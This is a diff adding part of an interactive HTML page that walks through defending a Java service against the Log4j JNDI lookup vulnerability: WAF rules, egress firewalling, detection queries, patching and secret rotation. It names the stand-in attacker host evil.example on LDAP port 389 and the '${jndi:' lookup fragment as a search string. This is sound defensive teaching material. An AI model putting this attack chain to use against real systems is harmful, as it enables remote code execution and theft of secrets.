+{e:[],n:['waf'],t:'Block with WAF',d:{aws:'{waf}: AWS added Log4j rules to the managed Known Bad Inputs rule group within days of disclosure, and this request gets a 403. That covers HTTP through the load balancer, nothing else.',az:'{waf}: Microsoft added Log4j rules to the managed rule sets within days of disclosure, and this request gets a 403. That covers HTTP through the gateway, nothing else.'},p:'403'},
+{e:['q1'],t:'2. Passed to log4j',d:'The same string also arrives through an input the WAF never sees: a message in {q}. payments-api logs it with <code>log.info()</code>.',p:'log'},
+{e:['a3'],n:['fw'],t:'3. log4j queries the LDAP server',d:'log4j resolves the lookup, and Java tries to connect to evil.example on port 389. {fw} only allows the hosts payments-api needs, so the connection is dropped. Steps 4 and 5 never happen.',p:'LDAP'},
+{e:['d1','l1'],t:'Detect',d:{aws:'The firewall logs the dropped connection, and {det} watches DNS and flow logs for known bad hosts. A Logs Insights query over {logs} finds every logged <code>${jndi:</code> string and the message that carried it.',az:'Firewall logs flow into {det}, which raises an incident for the dropped connection. A KQL query in {logs} finds every logged <code>${jndi:</code> string and the message that carried it.'},p:'alert'},
+{e:['i1','i2'],t:'Find every copy',d:'{insp} lists every container image with a vulnerable log4j-core, including copies bundled inside other jars. payments-api is one of four.',p:'CVE'},
+{e:['c1'],t:'Patch log4j',d:'The team moves log4j-core to a current 2.x release (2.17.1 or later), and {ci} builds, tests and deploys the four services the same day. This is the illustration\'s "patch log4j", the fix that removes steps 2 to 5.',p:'patched'},
+{e:['s1'],t:'Clean up',d:'The service ran unpatched while exposed, so the team rotates the secrets it could read in {sec} and checks for anything new on the hosts: users, cron jobs, unknown processes.',p:'rotate'}],
+extra:[['DNS filtering','Route 53 Resolver DNS Firewall','Azure Firewall as DNS proxy, with FQDN rules','Stops lookups of hosts the service never needs.'],
+['Emergency setting (2.10 to 2.14.1)','JAVA_TOOL_OPTIONS=-Dlog4j2.formatMsgNoLookups=true in the task definition','The same environment variable in the pod spec','A stopgap only; it missed some code paths. Patch.']]});
+}
+</script>
+<script type="module">const h=self.claude?.hot,$=i=>document.getElementById(i),v=e=>/checkbox|radio/.test(e.type)?e.checked:e.value,was={},t={},L=new Promise(r=>addEventListener('DOMContentLoaded',r)).then(()=>document.querySelectorAll('input,textarea,select').forEach(e=>{if(/^[cr]|-o/.test(e.type)||!/[^a-z](file|select-m.*|pass(wd|words?|code|phrase|port)?|pwd|[a-z]*(secret|token)|(api|private)[\W_]*keys?|cc(n.*)?|(credit|debit)?card(n.*)?|cv[vc]|security[\W_]*(code|num.*)|ssn|iban|pin(code)?|t?otp|(account|routing)[\W_]*n(um(ber)?|o)|one-time)[^a-z]/i.test(['',e.type,e.id,e.name,e.autocomplete,e.ariaLabel,e.placeholder,e.labels?.[0]?.textContent,''].join().replace(/[A-Z]+/g,c=>' '+c)))was[e.id]=v(e)}));let n=0;for(const x of['keydown','pointerdown'])addEventListener(x,e=>e.isTrusted&&(n=0),true);addEventListener('input',e=>{t[e.target.id]=1;h?.snapshot(()=>({_:Object.keys(t).filter(i=>i in was&&$(i)).map(i=>[i,was[i],v($(i))]),n:n+1}))},true);h?.ready(async d=>{await L;if((n=d.n|0)<9)d._?.forEach(([i,a,b])=>{const e=$(i),c=e&&v(e);if(e&&was[i]===a&&c!==b)if(b===!!b)e.click();else if(e.value=b,e.value!==b)e.value=c;else for(const x of['input','change'])e.dispatchEvent(new Event(x,{bubbles:true}))})})</script>
+</body>
+</html>
